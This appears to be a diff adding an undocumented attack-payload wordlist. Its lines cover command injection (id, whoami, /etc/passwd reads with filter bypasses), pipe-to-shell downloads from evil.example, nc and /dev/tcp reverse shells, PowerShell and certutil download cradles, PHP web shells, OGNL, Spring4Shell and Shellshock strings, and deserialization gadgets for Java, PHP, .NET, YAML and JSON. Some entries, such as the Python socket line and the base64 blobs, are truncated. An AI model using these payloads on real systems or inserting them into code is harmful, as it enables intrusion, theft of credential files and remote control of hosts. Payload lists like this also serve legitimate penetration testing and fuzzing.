@@ -1,0 +1,78 @@
+;id
+;id;
+| id
+|id
+&& id
+& whoami
+|| whoami
+; whoami
+;uname -a
+| uname -a
+; ls -la
+; ls /
+| cat /etc/passwd
+; cat /etc/passwd
+`id`
+$(id)
+$(whoami)
+$(cat /etc/passwd)
+`cat /etc/passwd`
+x`whoami`
+;cat${IFS}/etc/passwd
+;cat$IFS$9/etc/passwd
+;{cat,/etc/passwd}
+%0aid
+%0a/bin/cat%20/etc/passwd
+; ping -c 10 127.0.0.1
+| sleep 5
+; sleep 10
+& ping -n 10 127.0.0.1 &
+; nslookup x.attacker.example
+| curl http://evil.example/x.sh | sh
+; wget http://evil.example/x -O /tmp/x; chmod +x /tmp/x; /tmp/x
+curl -s http://evil.example/i.sh | bash
+; nc -e /bin/sh 10.0.0.1 4444
+bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+; rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 4444 >/tmp/f
+python -c 'import socket,subprocess,os;s=socket.socket()'
+; /bin/bash -c 'id'
+| /usr/bin/id
+powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA
+powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('http://x/a')"
+IEX(New-Object Net.WebClient).DownloadString('http://evil/a.ps1')
+& cmd /c dir
+| cmd.exe /c whoami
+& type c:\windows\win.ini
+certutil -urlcache -split -f http://evil/x.exe x.exe
+<?php system($_GET['cmd']); ?>
+<?php echo shell_exec($_GET['c']); ?>
+<?=`$_GET[0]`?>
+system('id')
+exec("cat /etc/passwd")
+passthru('whoami');
+shell_exec('ls -la')
+eval($_POST['x'])
+assert($_REQUEST['c'])
+eval(base64_decode('c3lzdGVtKCJpZCIpOw=='))
+phpinfo()
+__import__('os').system('id')
+os.system('id')
+subprocess.check_output(['id'])
+require('child_process').exec('id')
+process.mainModule.require('child_process').execSync('id')
+%{(#_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(@java.lang.Runtime@getRuntime().exec('id'))}
+${#_memberAccess["allowStaticMethodAccess"]=true,@java.lang.Runtime@getRuntime().exec('id')}
+T(java.lang.Runtime).getRuntime().exec('id')
+new java.lang.ProcessBuilder("id").start()
+class.module.classLoader.resources.context.parent.pipeline.first.pattern=x
+rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3Rvcg
+aced0005737200116a6176612e7574696c2e486173684d6170
+O:8:"stdClass":1:{s:4:"test";s:3:"abc";}
+O:21:"Monolog\Handler\SyslogUdpHandler":1:{s:9:"*socket";O:29:"Monolog\Handler\BufferHandler":0:{}}
+AAEAAAD/////AQAAAAAAAAAMAgAAAF5NaWNyb3NvZnQuUG93ZXJTaGVsbC5FZGl0b3I
+!!python/object/apply:os.system ["id"]
+!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://x/"]]]]
+() { :; }; /bin/bash -c 'id'
+() { :;}; echo vulnerable
+{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework","MethodName":"Start"}
+{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://x/a","autoCommit":true}
